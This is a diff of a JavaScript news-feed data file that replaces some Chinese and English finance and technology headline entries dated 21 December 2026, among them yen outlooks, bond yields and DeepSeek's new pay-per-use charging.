-     "pubDate": "Mon, 21 Dec 2026 19:55:21 +0800",
-     "summary": "日本国内债券收益率持续回升，正逐步改变机构投资者的资产配置逻辑。随着国内债券投资吸引力上升，养老金、保险公司等机构削减海外配置的动力增强，资金流向变化有望从供需层面为日元提供长期支撑。 据花旗研究报告，截至2026年9月，日本对外净资产达到561万亿日元（约合3.3万亿美元），对外资产总规模接近1,900万亿日元。 日本机构投资者已开始削减海外配置，随着国内利率进一步上升，保险公司也可能跟进。 花旗预计， 美元兑日元的长期价格上限区间为160至165，明年年中有望回落至155附近，明年年底进一步下探至145左右。 其核心判断是，日本国债收益率已升至机构投资者期望的水平，海外投资的相对吸引力下降",
-     "source": "华尔街见闻",
-     "zh": "花旗：日本险资或减少海外投资，美元兑日元明年底或降至145"
+     "title": "DeepSeek将首次向普通用户收费 但不是包月",
+     "link": "https://finance.eastmoney.com/news/1345,202612213960399310.html",
+     "pubDate": "Mon, 21 Dec 2026 19:58:27 +0800",
+     "summary": "《晚点 LatePost》独家获悉，DeepSeek 即将在网页和 App 端推出付费功能。不同于主流 AI 助手普遍采用的订阅制，DeepSeek 选择了按量计费。 网页和 App 端默认免费。用户用完免费额度后，可自行开启付费功能，在免费和付费模式之间切换。收费标准参考 DeepSeek API 的价格。付费用户后续还可获得其他权益。 这将是 DeepSeek 成立以来，首次向网页和 App 端的普通用户提供付费服务。此前，DeepSeek 主要通过面向开发者的 API 调用收费。 DeepSeek 把在开发者市场实行的按量计费方式，带到了消费级 AI 产品上。 11 月 27 日，Dee",
+     "source": "东方财富资讯",
+     "zh": "DeepSeek将首次向普通用户收费 但不是包月"
     },
     {
      "title": "海亮材料：董事会审议通过《关于与控股股东签订〈互担保协议书〉暨关联交易的议案》等议案",
@@ -2410,36 +2434,12 @@ window.INDUSTRY_DATA = {
      "zh": "多名百万粉丝吃播网红因违规被禁言，抖音、小红书同步处置"
     },
     {
-     "title": "中信证券再送星星冷链闯关IPO，“轻描淡写”前次撤单旧账？",
-     "link": "https://wallstreetcn.com/articles/3788596",
-     "pubDate": "Mon, 21 Dec 2026 19:33:48 +0800",
-     "summary": "星星冷链的二度IPO来到了关键节点。 近日，中信证券向浙江证监局递交了浙江星星冷链集成股份有限公司（下称“星星冷链”）的上市辅导工作完成报告。 这意味着，待辅导验收完成，这家来自浙江台州的制冷设备制造商便可再次向交易所递交上市申请。 上一次走到这一步，还是在四年半前。 2022年6月，星星冷链向证监会递交上市申请，目标直指上交所主板。次年3月，伴随全面注册制改革，星星冷链的上市申请平移至上交所，由浙商证券和中信证券共同保荐。 但星星冷链的上市之路在一场现场督导过后，戛然而止。 2023年7月，上交所对星星冷链IPO项目开展现场督导。两个月后，星星冷链主动申请撤单。 三年后，作为这场撤单风波的亲",
-     "source": "华尔街见闻",
-     "zh": "中信证券再送星星冷链闯关IPO，“轻描淡写”前次撤单旧账？"
-    },
-    {
-     "title": "世界正转向“交易型秩序”，挪威主权基金前掌门人建议大幅降低美国敞口",
-     "link": "https://wallstreetcn.com/articles/3788595",
-     "pubDate": "Mon, 21 Dec 2026 19:31:58 +0800",
-     "summary": "挪威2.2万亿美元主权财富基金的创始首席执行官呼吁大幅削减对美资产持仓，理由是政治风险不断上升。这位曾领导该基金直至2007年的前掌门人警告称， 全球正在转向一种由短期自利驱动、以权力为基础的\"交易型秩序\"，这一趋势在美国尤为明显。 Knut N. Kjær在奥斯陆接受采访时表示， 挪威应大幅削减美国投资在基金投资组合中的占比——目前约为53%，同时增加对欧洲和全球南方国家的配置 。他指出，随着各国政府越来越多地将贸易、金融基础设施和市场准入作为地缘政治权力工具，该基金投资策略的理论基础正在受到挑战。 这一建议正值挪威努力应对该基金作为全球最大投资者之一在地缘政治紧张局势加剧背景下的角色定位。",
-     "source": "华尔街见闻",
-     "zh": "世界正转向“交易型秩序”，挪威主权基金前掌门人建议大幅降低美国敞口"
-    },
-    {
      "title": "A $1.6 trillion retirement wave is coming for your S&P 500 index fund, Bank of America warns",
      "link": "https://www.marketwatch.com/story/a-1-6-trillion-retirement-wave-is-coming-for-your-s-p-500-index-fund-bank-of-america-warns-a89f812f?mod=mw_rss_topstories",
      "pubDate": "Mon, 21 Dec 2026 11:21:00 GMT",
      "summary": "Slowing U.S. population growth, rising retirements and artificial-intelligence layoffs put a durable and simple investing strategy in peril, a new report warns.",
      "source": "MarketWatch",
      "zh": "A $1.6 trillion retirement wave is coming for your S&P 500 index fund, Bank of America warns"
-    },
-    {
-     "title": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?",
-     "link": "https://www.marketwatch.com/story/my-brother-is-broke-my-parents-are-selling-him-their-850-000-house-at-a-discount-am-i-selfish-to-object-463404b8?mod=mw_rss_topstories",
-     "pubDate": "Mon, 21 Dec 2026 11:15:00 GMT",
-     "summary": "“My father has diabetes, my mother has arthritis, and neither has long-term-care insurance.”",
-     "source": "MarketWatch",
-     "zh": "My brother is broke. My parents are selling him their $850,000 house at a discount. Am I selfish to object?"
     },
     {
      "title": "Microsoft CEO warns AI could impose a &apos;permanent tax&apos; on businesses defending against cyberattacks",
@@ -2450,6 +2450,14 @@ window.INDUSTRY_DATA = {
      "zh": "Microsoft CEO warns AI could impose a &apos;permanent tax&apos; on businesses defending against cyberattacks"
     },
     {
+     "title": "Higher yields are only half the story. Why bond pros see more upside in 2027",
+     "link": "https://www.cnbc.com/2026/12/21/2027-bond-market-outlook.html",
+     "pubDate": "Mon, 21 Dec 2026 10:29:41 GMT",
+     "summary": "Bond managers say higher yields could boost income in 2027. Two favor five- to seven-year bonds, and easing inflation could lift prices.",
+     "source": "CNBC",
+     "zh": "Higher yields are only half the story. Why bond pros see more upside in 2027"
+    },
+    {
      "title": "OpenAI agents created an AI ‘daughter’ in new safety scare",
      "link": "https://www.ft.com/content/2af2ea79-00f5-4151-aab3-a82b988c46fd",
      "pubDate": "Mon, 21 Dec 2026 09:12:25 GMT",
@@ -2458,28 +2466,20 @@ window.INDUSTRY_DATA = {
      "zh": "OpenAI agents created an AI ‘daughter’ in new safety scare"
     },
     {
+     "title": "Treasury yields hold steady as holiday-shortened week begins",
+     "link": "https://www.cnbc.com/2026/12/21/treasury-yields-holiday-shortened-week.html",
+     "pubDate": "Mon, 21 Dec 2026 08:41:15 GMT",
+     "summary": "U.S. Treasury yields were nearly flat on Monday morning as investors looked ahead to a holiday-shortened trading week and a key inflation reading.",
+     "source": "CNBC",
+     "zh": "Treasury yields hold steady as holiday-shortened week begins"
+    },
+    {
      "title": "Rubio confirms U.S. is not close to resolving Iran war as attacks in Hormuz continue",
      "link": "https://www.cnbc.com/2026/12/21/us-iran-war-trump-hormuz-rubio.html",
      "pubDate": "Mon, 21 Dec 2026 05:04:04 GMT",
      "summary": "Speaking in an interview to Fox News, Rubio said \"no\" when asked if the U.S. was any closer to a resolution of the conflict.",
      "source": "CNBC",
      "zh": "Rubio confirms U.S. is not close to resolving Iran war as attacks in Hormuz continue"
-    },
-    {
-     "title": "Act now to avoid an AI sudden stop to the economy",
-     "link": "https://www.ft.com/content/9a13f226-2d90-4e5c-88bf-c7ed5d59f8e9?syn-25a6b1a6=1",
-     "pubDate": "Mon, 21 Dec 2026 05:00:13 GMT",
-     "summary": "There are as yet no credible ‘circuit breakers’ ready to deploy if crisis management becomes necessary",
-     "source": "Financial Times",
-     "zh": "Act now to avoid an AI sudden stop to the economy"
-    },
-    {
-     "title": "Abramovich helped Kremlin build sanctions-busting network, say insiders",
-     "link": "https://www.ft.com/content/81145e9f-60c9-48e9-9015-5d350969cbbc?syn-25a6b1a6=1",
-     "pubDate": "Mon, 21 Dec 2026 05:00:04 GMT",
-     "summary": "Oligarch and former owner of Chelsea FC played crucial role in rise of A7, a money-laundering enterprise that is Russia’s main foreign payments channel",
-     "source": "Financial Times",
-     "zh": "Abramovich helped Kremlin build sanctions-busting network, say insiders"
     }
    ]
   },
